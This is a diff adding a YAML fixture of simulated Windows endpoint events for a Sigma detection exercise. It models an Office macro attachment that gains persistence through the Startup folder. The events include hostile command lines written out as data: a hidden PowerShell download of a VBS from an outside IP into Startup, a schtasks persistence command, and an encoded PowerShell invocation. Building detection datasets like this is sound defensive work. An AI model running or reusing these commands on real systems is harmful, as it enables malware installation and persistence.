@@ -1,0 +1,158 @@
+# Ataque atk-007: adjunto Office que escribe en la carpeta Startup
+# (spec B6 §5) — persistencia de usuario que sobrevive a cerrar Office.
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-oficina se miden los
+# FP: Office escribe .tmp en Temp y archivos en Downloads, nunca en
+# Start Menu\Programs\Startup.
+
+- id: ax-007-e01
+  ts: '2026-04-15T16:05:12Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+    pid: 3402
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4666
+    cmdline: '"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\v.sosa\Downloads\Acta_Reunion.docm"'
+  integrity: Medium
+- id: ax-007-e02
+  ts: '2026-04-15T16:05:33Z'
+  type: file_create
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4666
+  file:
+    path: C:\Users\v.sosa\AppData\Roaming\Microsoft\Templates\Normal.dotm.lock
+    name: Normal.dotm.lock
+- id: ax-007-e03
+  ts: '2026-04-15T16:05:41Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4666
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4722
+    cmdline: powershell.exe -nop -w hidden -c (New-Object Net.WebClient).DownloadFile('http://185.244.25.64/chk.vbs','C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\chk.vbs')
+  integrity: Medium
+- id: ax-007-e04
+  ts: '2026-04-15T16:05:44Z'
+  type: file_create
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4722
+  file:
+    path: C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\chk.vbs
+    name: chk.vbs
+- id: ax-007-e05
+  ts: '2026-04-15T16:05:58Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Windows\System32\explorer.exe
+    pid: 2204
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4771
+    cmdline: wscript.exe "C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\chk.vbs"
+  integrity: Medium
+- id: ax-007-e06
+  ts: '2026-04-15T16:06:19Z'
+  type: network_connection
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4771
+  dst:
+    ip: 185.244.25.64
+    port: 443
+    hostname: sync-docscloud.io
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 640
+- id: ax-007-e07
+  ts: '2026-04-15T16:07:02Z'
+  type: file_create
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4771
+  file:
+    path: C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\winhost.lnk
+    name: winhost.lnk
+- id: ax-007-e08
+  ts: '2026-04-15T16:07:35Z'
+  type: registry_set
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4771
+  registry:
+    key: HKCU\Environment
+    value: TEMP
+    data: C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Templates
+- id: ax-007-e09
+  ts: '2026-04-15T16:08:11Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Windows\System32\wscript.exe
+    pid: 4771
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 4833
+    cmdline: cmd.exe /c schtasks /create /tn OfficeUpdate /tr "wscript.exe C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\chk.vbs" /sc daily
+  integrity: Medium
+- id: ax-007-e10
+  ts: '2026-04-15T16:08:47Z'
+  type: network_connection
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Templates\winupd.exe
+    pid: 4877
+  dst:
+    ip: 185.244.25.64
+    port: 443
+    hostname: sync-docscloud.io
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 12288
+- id: ax-007-e11
+  ts: '2026-04-15T16:09:30Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Templates\winupd.exe
+    pid: 4877
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4922
+    cmdline: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-007-e12
+  ts: '2026-04-15T16:10:14Z'
+  type: file_create
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4922
+  file:
+    path: C:\Users\v.sosa\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\syschk.lnk
+    name: syschk.lnk
